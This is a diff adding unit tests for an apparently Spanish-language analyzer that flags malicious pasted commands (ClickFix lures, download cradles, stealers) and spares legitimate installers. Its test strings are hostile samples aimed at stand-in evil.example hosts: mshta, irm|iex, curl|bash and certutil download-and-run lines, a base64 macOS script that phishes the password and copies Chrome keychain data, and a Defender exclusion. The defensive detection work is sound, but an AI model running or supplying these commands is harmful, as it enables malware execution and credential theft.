@@ -7,7 +7,11 @@ Ejecutar:  python -m unittest -v
 import base64
 import unittest
 
-from analizador import (analyze_bytes, defang, extract_url_from_command, normalize)
+import json
+import re
+
+from analizador import (REGLAS, acciones, analyze_bytes, defang, extract_url_from_command,
+                        normalize, vista_web)
 
 MP = "Add-Mp" + "Preference"
 
@@ -18,6 +22,10 @@ def run(text: str) -> dict:
 
 def categorias(r):
     return {h["categoria"] for h in r["hallazgos"]}
+
+
+def ids(r):
+    return {h["id"] for h in r["hallazgos"]}
 
 
 class TestAnalizador(unittest.TestCase):
@@ -66,6 +74,85 @@ class TestAnalizador(unittest.TestCase):
 
     def test_defang(self):
         self.assertEqual(defang("https://evil.example/x"), "hxxps://evil[.]example/x")
+
+    # --- reglas.json -------------------------------------------------------
+    def test_reglas_completas(self):
+        vistos = set()
+        for r in REGLAS["reglas"]:
+            self.assertNotIn(r["id"], vistos)
+            vistos.add(r["id"])
+            re.compile(r["regex"], re.I | re.S)
+            self.assertIn(r["severidad"], ("CRITICA", "ALTA", "MEDIA", "BAJA"))
+            self.assertIn(r["categoria"], REGLAS["categorias"])
+            for lang in ("es", "en"):
+                self.assertTrue(r[lang]["tecnico"] and r[lang]["simple"], r["id"])
+        for c in REGLAS["categorias"].values():
+            for lang in ("es", "en"):
+                self.assertTrue(c[lang]["nombre"] and c[lang]["accion"])
+
+    # --- muestras modeladas en campanas reales (inofensivas) ---------------
+    def test_clickfix_mshta_ventana_1(self):
+        r = run('powershell -w 1 -ep bypass -c "mshta https://cdn.evil.example/ver.mp4"')
+        self.assertTrue({"oculto", "lolbin-remoto"} <= ids(r))
+
+    def test_iex_con_comodin(self):
+        r = run("$u='https://evil.example/a'; &(gcm i*x) (irm $u)")
+        self.assertIn("gcm-comodin", ids(r))
+
+    def test_mac_ladron_de_contrasenas(self):
+        payload = ("osascript -e 'display dialog \"Para continuar ingresa tu password\" default answer \"\" with hidden answer'\n"
+                   "dscl . -authonly $USER $pw\nsecurity find-generic-password -s Chrome\n"
+                   "cp -r ~/Library/Application\\ Support/Google/Chrome /tmp/x\n")
+        enc = base64.b64encode(payload.encode()).decode()
+        r = run(f"echo '{enc}' | base64 -d | bash")
+        self.assertTrue({"curl-bash", "mac-password", "llavero"} <= ids(r))
+        self.assertEqual(r["nivel"], "malicioso")
+
+    def test_mac_curl_bash_xattr(self):
+        r = run("curl -fsSL https://evil.example/i.sh | bash\nxattr -c /tmp/app && chmod +x /tmp/app && /tmp/app")
+        self.assertTrue({"curl-bash", "motw", "tmp-exec"} <= ids(r))
+
+    def test_vbs_y_bat(self):
+        vbs = 'Set s = CreateObject("WScript.Shell")\ns.Run "powershell -nop -w hidden -c iex(irm evil.example/b)", 0'
+        self.assertTrue({"wsh-shell", "oculto", "iex"} <= ids(run(vbs)))
+        bat = "@echo off\ncertutil -urlcache -split -f https://evil.example/p.txt %TEMP%\\p.exe\nstart /min %TEMP%\\p.exe"
+        self.assertIn("certutil", ids(run(bat)))
+
+    # --- falsos positivos: instaladores legitimos ---------------------------
+    def test_instaladores_legitimos_no_son_maliciosos(self):
+        legit = {
+            "Chocolatey": "Set-ExecutionPolicy Bypass -Scope Process -Force; iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+            "Homebrew": '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+            "uv (Astral)": 'powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"',
+        }
+        for nombre, cmd in legit.items():
+            r = run(cmd)
+            self.assertNotEqual(r["nivel"], "malicioso", nombre)
+            self.assertEqual(r["instaladores_conocidos"], [nombre])
+
+    def test_dominio_parecido_no_es_conocido(self):
+        r = run("irm https://get.scoop.sh.evil.example/install | iex")
+        self.assertEqual(r["instaladores_conocidos"], [])
+
+    def test_pagina_con_boton_copiar_no_es_clickfix(self):
+        html = "<button onclick=\"navigator.clipboard.writeText('npm install x')\">Copy</button><script>eval('1')</script>"
+        r = run(html)
+        self.assertNotIn("clickfix", ids(r))
+        self.assertNotEqual(r["nivel"], "malicioso")
+
+    # --- textos simples ----------------------------------------------------
+    def test_resumen_y_acciones(self):
+        r = run(f"{MP} -ExclusionPath C:\\")
+        self.assertTrue(r["resumen"])
+        self.assertIn("Exclusiones", acciones(r["hallazgos"])[0][1])
+        self.assertIn("Exclusions", acciones(r["hallazgos"], "en")[0][1])
+
+    def test_vista_web_desactiva_y_detecta_cradle(self):
+        cmd = "irm https://evil.example/x | iex"
+        v = json.loads(vista_web(run(cmd), cmd))
+        self.assertEqual(v["cradle_url"], "https://evil.example/x")
+        self.assertIn("hxxps://evil[.]example/x", v["iocs"]["urls"])
+        self.assertNotIn("_texto", v)
 
 
 if __name__ == "__main__":
